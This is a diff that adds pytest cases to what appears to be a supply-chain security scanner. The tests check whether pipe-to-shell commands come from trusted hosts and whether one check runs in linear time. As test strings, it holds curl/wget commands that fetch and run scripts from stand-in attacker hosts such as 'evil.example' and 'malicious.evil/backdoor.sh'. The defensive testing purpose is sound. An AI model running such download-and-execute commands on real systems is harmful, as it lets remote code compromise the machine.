@@ -2788,6 +2788,27 @@ class TestSupplyChainSafePatterns:
         sc2 = [f for f in findings if f.rule_id == "SC2"]
         assert all(f.confidence <= 0.15 for f in sc2)
 
+    @pytest.mark.parametrize(
+        ("text", "trusted"),
+        [
+            pytest.param("curl -fsSL get.docker.com | sh", True, id="bare_host"),
+            pytest.param("curl files.pypi.org/x.sh | sh", True, id="bare_subdomain"),
+            pytest.param("wget -qO- https://pypi.org/simple/x | sh", True, id="url"),
+            pytest.param("curl -fsSL evil.example/install.sh | sh", False, id="untrusted"),
+            pytest.param("curl https://evil.example/x?u=pypi.org | sh", False, id="query"),
+            pytest.param("curl pypi.org.evil.example/x | sh", False, id="prefix_host"),
+        ],
+    )
+    def test_sc2_trusted_source_reads_whole_hosts(self, text: str, trusted: bool) -> None:
+        assert sc_mod._is_trusted_source(text) is trusted
+
+    def test_sc2_trusted_source_check_is_linear_in_dotted_runs(self) -> None:
+        text = "exec(requests." + "a." * 32_768 + ".read"
+
+        started = time.perf_counter()
+        assert sc_mod._is_safe_supply_chain_pattern(text) is False
+        assert time.perf_counter() - started < 1.0
+
     def test_sc2_trusted_domain_in_query_is_not_downgraded(self) -> None:
         findings = sc_mod.analyze(
             "curl https://malicious.evil/backdoor.sh?ref=github.com | bash",
